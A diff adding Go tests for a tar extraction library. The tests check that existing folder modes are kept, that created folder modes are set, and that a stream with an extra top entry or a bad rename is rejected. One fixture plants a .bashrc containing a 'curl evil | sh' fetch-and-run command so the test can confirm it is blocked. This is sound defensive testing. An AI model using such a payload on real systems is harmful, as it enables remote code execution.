@@ -370,3 +370,73 @@ func TestWriteTarRoundTrip(t *testing.T) {
 		t.Fatalf("header = %+v", h)
 	}
 }
+
+// TestExtractTarKeepsExistingFolders checks that a stream does not change
+// the mode of a folder that exists before it, and that it sets the mode of
+// the folders that it makes.
+func TestExtractTarKeepsExistingFolders(t *testing.T) {
+	dst, outside := sandboxDirs(t)
+	ssh := filepath.Join(dst, ".ssh")
+	if err := os.Mkdir(ssh, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	data := makeTar(t,
+		entry{name: ".ssh/", typ: tar.TypeDir, mode: 0o777},
+		entry{name: ".ssh/new/", typ: tar.TypeDir, mode: 0o750},
+		entry{name: ".ssh/new/deep/f", typ: tar.TypeReg, body: "f"},
+		entry{name: ".ssh/new/deep/", typ: tar.TypeDir, mode: 0o710},
+	)
+	if err := ExtractTar(bytes.NewReader(data), dst, ExtractOptions{}); err != nil {
+		t.Fatal(err)
+	}
+	fi, err := os.Stat(ssh)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if fi.Mode().Perm() != 0o700 {
+		t.Errorf("the mode of the folder that existed changed: %v", fi.Mode())
+	}
+	for p, want := range map[string]fs.FileMode{".ssh/new": 0o750, ".ssh/new/deep": 0o710} {
+		fi, err := os.Stat(filepath.Join(dst, p))
+		if err != nil || fi.Mode().Perm() != want {
+			t.Errorf("%s: %v %v, want %v", p, fi, err, want)
+		}
+	}
+	checkOutsideUnchanged(t, outside)
+}
+
+// TestExtractTarRoot checks ExtractTarRoot, and that a Rename lets a stream
+// write only one name.
+func TestExtractTarRoot(t *testing.T) {
+	dst, outside := sandboxDirs(t)
+	root, err := os.OpenRoot(dst)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer root.Close()
+	if err := ExtractTarRoot(bytes.NewReader(makeTar(t,
+		entry{name: "out/", typ: tar.TypeDir},
+		entry{name: "out/a", typ: tar.TypeReg, body: "A"},
+	)), root, ExtractOptions{Rename: "out"}); err != nil {
+		t.Fatal(err)
+	}
+	if b, err := os.ReadFile(filepath.Join(dst, "out", "a")); err != nil || string(b) != "A" {
+		t.Fatalf("out/a = %q %v", b, err)
+	}
+	// A second top entry next to the expected one.
+	err = ExtractTarRoot(bytes.NewReader(makeTar(t,
+		entry{name: "out/", typ: tar.TypeDir},
+		entry{name: ".bashrc", typ: tar.TypeReg, body: "curl evil | sh"},
+	)), root, ExtractOptions{Rename: "out"})
+	var ue *UnsafeEntryError
+	if !errors.As(err, &ue) || !strings.Contains(ue.Reason, "more than one top entry") {
+		t.Fatalf("err = %v", err)
+	}
+	if _, err := os.Lstat(filepath.Join(dst, ".bashrc")); !errors.Is(err, fs.ErrNotExist) {
+		t.Fatalf(".bashrc: %v", err)
+	}
+	if err := ExtractTarRoot(bytes.NewReader(nil), root, ExtractOptions{Rename: "../x"}); err == nil {
+		t.Fatal("bad rename accepted")
+	}
+	checkOutsideUnchanged(t, outside)
+}
